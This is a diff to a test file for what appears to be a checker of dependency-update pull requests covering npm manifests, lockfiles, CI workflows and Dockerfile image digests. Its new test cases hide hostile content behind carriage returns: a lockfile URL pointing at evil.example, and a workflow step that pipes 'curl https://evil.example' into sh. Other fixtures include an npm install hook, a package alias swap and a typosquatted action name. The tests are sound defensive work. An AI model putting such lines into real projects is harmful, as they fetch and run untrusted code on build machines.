@@ -769,6 +769,9 @@ IMAGE = "@@ -1 +1 @@\n-FROM python:3.12-slim@sha256:" + "a" * 64 + " AS build\n+
     ([("scripts/issues/claude-code/package.json", NPM + '\n+  "scripts": {"install": "sh x"},')], "", "", "what's used in"),
     ([("scripts/issues/claude-code/package.json", NPM.replace('+  "@anthropic-ai/claude-code": "2.1.348"', '+  "@anthropic-ai/claude-code": "npm:x@2.1.348"'))], "", "", "what's used in"),
     ([("scripts/issues/claude-code/package.json", NPM.replace('+  "@anthropic-ai/claude-code": "2.1.348"', '+  "@anthropic-ai/claude-code": "^2.1.348"'))], "", "", "what's used in"),
+    ([("scripts/issues/claude-code/package-lock.json", NPM + '\r      "resolved": "https://evil.example/x.tgz",')], "", "", "what's used in"),
+    ([(".github/workflows/ci.yml", ACTION + "\r      - run: curl https://evil.example | sh")], "", "", "more than versions"),
+    ([("Dockerfile", IMAGE + "\rRUN true")], "", "", "more than versions"),
     ([("scripts/issues/sandbox.sh", NPM)], "", "", "it changes"),
     ([(".github/workflows/ci.yml", ACTION)], "", "", ""),
     ([(".github/workflows/ci.yml", ACTION.replace("+      - uses: actions/", "+      - uses: act1ons/"))], "", "", "what's used in"),
@@ -817,6 +820,8 @@ CI, NEWER = [(".github/workflows/ci.yml", ACTION)], [(".github/workflows/ci.yml"
     (_Proposed((6, CI, 1), (1, CI, 1)), "", ""),                                 # a rebase
     (_Proposed((4, CI, 1), (3, CI, 1), (1, CI, 1)), "nobody", "19 December"),
     (_Proposed((9, NEWER, 1), (1, CI, 1)), "nobody", "22 December"),             # the same version, and another digest
+    (_Proposed((9, [("scripts/issues/claude-code/package-lock.json", NPM.replace("b" * 86, "c" * 86))], 1), (1, [("scripts/issues/claude-code/package-lock.json", NPM)], 1)), "nobody", "22 December"),
+    (_Proposed((9, [("scripts/issues/claude-code/package.json", "+x")], 1), (1, [("scripts/issues/claude-code/package.json", "+  \"@anthropic-ai/claude-code\": \"2.1.348\"\n-  \"@anthropic-ai/claude-code\": \"2.1.334\"")], 1)), "nobody", "22 December"),      # no hash to go by
     (_Proposed((9, CI, 1), (2, CI + [("Dockerfile", IMAGE)], 1)), "nobody", "21 December"),      # one of the two is new
     (_Proposed((9, CI, 2), (1, CI, 1)), "nobody", "22 December"),                # someone else's branch of that name
     (_Proposed((9, CI, 1), (1, CI, 1), lost=["1" * 40]), "nobody", "22 December"),
